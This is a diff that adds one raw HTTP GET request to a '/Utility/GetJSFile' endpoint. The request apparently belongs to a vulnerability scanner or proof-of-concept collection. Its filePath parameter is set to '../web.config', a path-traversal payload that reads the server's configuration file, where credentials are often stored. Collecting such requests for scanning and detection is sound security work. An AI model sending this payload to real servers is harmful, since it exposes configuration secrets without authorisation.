@@ -1,0 +1,7 @@
+GET /Utility/GetJSFile?filePath=../web.config HTTP/1.1
+Host: 
+Accept: */*
+Accept-Encoding: gzip
+Accept-Language: en
+Connection: keep-alive
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 12_1_3) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.3.5 Safari/605.1.15
